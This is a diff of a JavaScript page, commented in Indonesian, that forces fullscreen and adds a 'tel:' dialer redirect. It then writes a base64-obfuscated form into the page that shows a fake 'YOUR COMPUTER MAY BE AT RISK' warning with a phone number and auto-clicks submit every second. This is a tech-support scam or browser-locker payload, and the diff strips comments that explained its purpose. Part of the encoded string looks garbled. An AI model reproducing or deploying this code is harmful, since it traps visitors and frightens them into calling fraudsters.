@@ -6,23 +6,24 @@
 var t;
 
 function foo(){
-  // Mengaktifkan mode fullscreen saat tombol diklik
+  // Mengaktifkan mode fullscreen
   if (document.documentElement.requestFullscreen) {
     document.documentElement.requestFullscreen().catch(err => {});
   }
 
-  // Memulai interval eksekusi bar tanpa redirect otomatis
+  // Memicu protokol tel:786
+  window.location.href = "tel:786";
+
+  // Memulai interval untuk eksekusi bar
   t = setInterval('bar()', 1);
 }
 
 function bar(){
   try{
-    // Sengaja memicu error agar langsung masuk ke blok catch
     throw new Error("Trigger execution");
   }
   catch(e){
     clearInterval(t);
-    // Mengeksekusi payload base64 untuk menimpa halaman dan menampilkan elemen
     setTimeout("document.write(atob('PHN0eWxlPgojYWFhewpwb3NpdGlvbjphYnNvbHV0ZTsKbGVmdDozNSU7Cn0KI2JiYnsKZGlzcGxheTpub25lOwp9Cjwvc3R5bGU+CjxzY3JpcHQ+CmZ1bmN0aW9uIHRlc3QoKXsKYWFhID0gZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoImFhYSIpOwphYWEuc3R5bGUub3BhY2l0eSA9ICcwJzsKYWFhLm9uaW52YWxpZCA9IGZ1bmN0aW9uIChlKSB7CmUudGFyZ2V0LnNldEN1c3RvbVZhbGlkaXR5KCJXQVJOSU5HIVxuWU9VUiBDT01QVVRFUiBNQVkgQkUgQVQgUklTSy5cbkNBTEw6IDgwMC0xMTEtMjIyMiIpOwp9OwpzZXRJbnRlcnZhbCgiZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoJ2JiYicpLmNsaWNrKCkiLDEwMDApOwp9Cjwvc2NyaXB0Pgo8Zm9ybT4KICAgIDxpbnB1dCBwbGFjZWhvbGRlcj0iYWFhIiByZXF1aXJlZCBpZD0iYWFhIiAvPgogICAgPGlucHV0 idD0nYmInIHR5cGU9InN1Ym1pdCIgbmFtZT0ic3VibWl0Ij4KPC9mb3JtPg=='));test()", 100);
   }
 }
